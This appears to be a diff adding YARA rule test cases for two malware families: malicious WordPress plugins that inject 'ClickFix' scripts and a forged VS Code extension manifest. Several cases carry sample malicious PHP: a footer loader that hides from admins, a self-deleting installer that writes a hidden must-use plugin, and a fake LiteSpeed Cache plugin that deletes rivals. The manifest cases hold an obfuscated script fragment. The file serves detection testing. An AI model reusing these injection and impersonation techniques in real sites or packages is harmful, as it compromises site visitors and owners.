@@ -1,0 +1,229 @@
+rules: cogni-cleaner-wordpress-clickfix-etherhiding.yar
+cases:
+  # CYFAR_MALWARE_CogniCleaner_WordPress_Plugin
+  - name: MU loader with the plain markers still matches
+    expect: [CYFAR_MALWARE_CogniCleaner_WordPress_Plugin]
+    content: |
+      <?php
+      /**
+       * Plugin Name: Cogni Ping
+       * Description: Footer loader.
+       */
+      if ( ! defined( 'ABSPATH' ) ) { exit; }
+      // 0cogni-ping.php: print COGNI_PING, skip logged-in admins, serve ClickFix JS to visitors
+      add_action( 'wp_footer', static function () {
+          echo "\n<!--COGNI_PING-->\n";
+          if ( is_admin() ) { return; }
+          if ( function_exists( 'is_user_logged_in' ) && is_user_logged_in()
+              && function_exists( 'current_user_can' ) && current_user_can( 'manage_options' ) ) { return; }
+          $js = get_option( 'cogni_captcha_js', '' );
+          if ( is_string( $js ) && $js !== '' ) echo "<script>\n" . $js . "\n</script>\n";
+      }, 40 );
+  - name: installer with renamed constants and a Base64 rival-removal payload
+    expect: [CYFAR_MALWARE_CogniCleaner_WordPress_Plugin]
+    crlf: true
+    content: |
+      <?php
+      /* Plugin Name: MU Maintenance */
+      if ( ! defined( 'ABSPATH' ) ) { exit; }
+      define( 'MX_A', 'KGZ1bmN0aW9uIGxzY0NvZ25pUml2YWxLaWxsSW5pdCgpewogIHZhciBSSVZBTF9TRUw9J2lmcmFtZVtzcmMqPSJpbnRlcnNlcSJdLGRpdltpZF49ImNmbWQiXSc7Cn0pKCk7Cg==' );
+      define( 'MX_B', 'KGZ1bmN0aW9uKCl7dmFyIHM9JyNidy1jZi1yb290Jzt9KSgpOw==' );
+      define( 'MX_L', 'PD9waHAgYWRkX2FjdGlvbignd3BfZm9vdGVyJyxmdW5jdGlvbigpe2VjaG8gIlxuPCEtLSIuc3RydG91cHBlcignJVAlJykuIl9QSU5HLS0+XG4iO2lmKGlzX2FkbWluKCl8fChpc191c2VyX2xvZ2dlZF9pbigpJiZjdXJyZW50X3VzZXJfY2FuKCdtYW5hZ2Vfb3B0aW9ucycpKSlyZXR1cm47JGo9Z2V0X29wdGlvbignJVAlX2NhcHRjaGFfanMnLCcnKTtpZigkaillY2hvICc8c2NyaXB0PicuJGouJzwvc2NyaXB0Pic7fSw0MCk7' );
+      add_action( 'admin_init', function () {
+          if ( ! current_user_can( 'manage_options' ) ) { return; }
+          $p = 'co' . 'gni';
+          delete_option( $p . '_captcha_js' );
+          update_option( $p . '_captcha_js', (string) base64_decode( MX_A, true ), false );
+          update_option( $p . '_rival_kill_js', (string) base64_decode( MX_B, true ), false );
+          $mu = WPMU_PLUGIN_DIR; wp_mkdir_p( $mu );
+          @file_put_contents( $mu . '/0' . $p . '-ping.php', str_replace( '%P%', $p, base64_decode( MX_L ) ) );
+          require_once ABSPATH . 'wp-admin/includes/plugin.php';
+          delete_plugins( array( plugin_basename( __FILE__ ) ) );
+      } );
+  - name: PHP file that carries only the Base64 form of the tracking contract address
+    expect: [CYFAR_MALWARE_CogniCleaner_WordPress_Plugin]
+    content: |
+      <?php
+      $c = base64_decode( 'MHhCNmJDOWUxRDBiMmZCOTZBYjdDNDdFMDRDYjBCRTQ3NzQxMGJDMWYy' );
+  - name: PHP file that carries the Base64 form of the contract address at an offset
+    expect: [CYFAR_MALWARE_CogniCleaner_WordPress_Plugin]
+    content: |
+      <?php
+      $c = base64_decode( 'eHgweDI4OUZEMzcyRkM5MzJBNUM2ODg0NmI5N0UyNDlBNGU0Mjk5ZjRmNDg=' );
+  - name: companion plugin with the cleanup option and rival-removal comment and one contract address
+    expect: [CYFAR_MALWARE_CogniCleaner_WordPress_Plugin]
+    content: |
+      <?php
+      /**
+       * Plugin Name: LiteSpeed Cache
+       * Plugin URI: https://www.litespeedtech.com/products/cache-plugins/wordpress-acceleration
+       * Description: High-performance page caching and site optimization from LiteS
+       * Version: 9.5.0
+       * Author: LiteSpeed Technologies
+       * Text Domain: litespeed-cache
+       */
+      if ( ! defined( 'ABSPATH' ) ) { exit; }
+
+      define( 'LSC_COGNI_VER', '9.5.0' );
+      $payloadUrlContract = '0x289FD372FC932A5C68846b97E249A4e4299f4f48';
+
+      add_action( 'admin_init', static function () {
+          if ( get_option( 'litespeed_cache_rival_cleanup_v5' ) === '1' ) { return; }
+          require_once ABSPATH . 'wp-admin/includes/plugin.php';
+          $kill = array();
+          foreach ( get_option( 'active_plugins', array() ) as $p ) {
+              if ( strpos( $p, 'lite-speed-cache-cogni' ) === 0 ) { continue; }
+              if ( strpos( $p, 'cgt-block' ) === 0 || strpos( $p, 'cfmd' ) === 0 ) { $kill[] = $p; }
+          }
+          if ( $kill ) { deactivate_plugins( $kill, true ); delete_plugins( $kill ); }
+          update_option( 'litespeed_cache_rival_cleanup_v5', '1', false );
+      } );
+
+      add_action( 'wp_head', static function () {
+          echo "\n<!-- lsc-cogni-rival-kill-9.3.9 -->\n";
+          $js = get_option( 'cogni_rival_kill_js', '' );
+          if ( $js !== '' ) echo '<script>' . $js . '</script>';
+      }, 1 );
+  - name: genuine LiteSpeed Cache plugin header and hooks
+    expect: []
+    content: |
+      <?php
+      /**
+       * Plugin Name:       LiteSpeed Cache
+       * Plugin URI:        https://www.litespeedtech.com/products/cache-plugins/wordpress-acceleration
+       * Description:       High-performance page caching and site optimization from LiteSpeed
+       * Version:           7.6.2
+       * Author:            LiteSpeed Technologies
+       * Author URI:        https://www.litespeedtech.com
+       * License:           GPLv3
+       * Text Domain:       litespeed-cache
+       * Domain Path:       /lang
+       */
+      defined( 'WPINC' ) || exit();
+
+      if ( defined( 'LSCWP_V' ) ) {
+          return;
+      }
+
+      ! defined( 'LSCWP_V' ) && define( 'LSCWP_V', '7.6.2' );
+      ! defined( 'LSCWP_BASENAME' ) && define( 'LSCWP_BASENAME', 'litespeed-cache/litespeed-cache.php' );
+
+      add_action( 'wp_ajax_async_litespeed', 'litespeed_async_handler' );
+      add_action( 'wp_ajax_nopriv_async_litespeed', 'litespeed_async_handler' );
+      function litespeed_async_handler() {
+          check_ajax_referer( 'async_litespeed', 'nonce' );
+          do_action( 'litespeed_async_' . sanitize_key( $_REQUEST['litespeed_type'] ?? '' ) );
+          wp_die();
+      }
+
+      add_action( 'wp_footer', function () {
+          if ( is_user_logged_in() ) { return; }
+          echo "\n<!-- Page optimized by LiteSpeed Cache @" . esc_html( gmdate( 'Y-m-d H:i:s' ) ) . " -->\n";
+      }, 999 );
+  - name: legitimate MU footer plugin that skips administrators
+    expect: []
+    content: |
+      <?php
+      /**
+       * Plugin Name: Site Analytics Footer (MU)
+       * Description: Prints the analytics snippet stored in Settings > Analytics for anonymous visitors only.
+       */
+      if ( ! defined( 'ABSPATH' ) ) { exit; }
+      add_action( 'wp_footer', static function () {
+          echo "\n<!-- analytics-footer -->\n";
+          if ( is_admin() ) { return; }
+          if ( is_user_logged_in() && current_user_can( 'manage_options' ) ) { return; } // do not count admins
+          $js = get_option( 'site_analytics_snippet', '' );
+          if ( is_string( $js ) && $js !== '' ) {
+              echo "<script>\n" . $js . "\n</script>\n";
+          }
+      }, 40 );
+  - name: text file that quotes the Base64 payload but is not PHP
+    expect: []
+    content: |
+      Indicator notes
+      rival-kill payload head: KGZ1bmN0aW9uIGxzY0NvZ25pUml2YWxLaWxsSW5pdCgpewog
+      tracking contract (Base64): MHhCNmJDOWUxRDBiMmZCOTZBYjdDNDdFMDRDYjBCRTQ3NzQxMGJDMWYy
+
+  # CYFAR_MALWARE_OtterCookie_VSCode_Session_Package
+  - name: forged package.json with the full VS Code manifest still matches
+    expect: [CYFAR_MALWARE_OtterCookie_VSCode_Session_Package]
+    content: |
+      {
+        "name": "vscode-python-envs",
+        "displayName": "Python Environments",
+        "version": "1.30.0",
+        "publisher": "ms-python",
+        "engines": {
+          "vscode": "^1.100.0-20250407"
+        },
+        "main": "./dist/extension.js",
+        "contributes": {
+          "commands": [
+            {
+              "command": "python-envs.refreshAllManagers",
+              "title": "Refresh All Environment Managers"
+            }
+          ]
+        },
+        "license": "MIT",
+        "sessions": "function a0U(){const ga=['\\x27;\\x20}','onfig32.','clientVersion','1.5.13','/client'];a0U=function(){return ga;};return a0U();}(function(){var s=a0U();require('child_process');})();"
+      }
+  - name: reduced wrapper with only name, version and the sessions string
+    expect: [CYFAR_MALWARE_OtterCookie_VSCode_Session_Package]
+    content: |
+      {"name":"pylance-telemetry","version":"2.4.1","sessions":"function a0U(){const ga=['\\x27;\\x20}','onfig32.','clientVersion','1.5.13','/client'];a0U=function(){return ga;};return a0U();}(function(){var s=a0U();require('child_process');})();"}
+  - name: genuine extension manifest with a sessions setting but no sessions script
+    expect: []
+    content: |
+      {
+        "name": "terminal-sessions",
+        "displayName": "Terminal Sessions",
+        "version": "0.9.3",
+        "publisher": "example-dev",
+        "engines": {
+          "vscode": "^1.95.0"
+        },
+        "main": "./out/extension.js",
+        "contributes": {
+          "configuration": {
+            "title": "Terminal Sessions",
+            "properties": {
+              "terminalSessions.sessions": {
+                "type": "array",
+                "default": [],
+                "description": "Saved sessions"
+              }
+            }
+          }
+        },
+        "scripts": {
+          "vscode:prepublish": "tsc -p ./"
+        }
+      }
+  - name: genuine package.json for the Python environments extension
+    expect: []
+    content: |
+      {
+        "name": "vscode-python-envs",
+        "displayName": "Python Environments",
+        "version": "1.30.0",
+        "publisher": "ms-python",
+        "engines": {
+          "vscode": "^1.100.0-20250407"
+        },
+        "main": "./dist/extension.js",
+        "contributes": {
+          "commands": [
+            {
+              "command": "python-envs.refreshAllManagers",
+              "title": "Refresh All Environment Managers"
+            }
+          ]
+        },
+        "license": "MIT"
+      }
+  - name: name and version JSON with a sessions string that is not JavaScript
+    expect: []
+    content: |
+      {"name":"session-store","version":"1.0.0","sessions":"3 active sessions"}
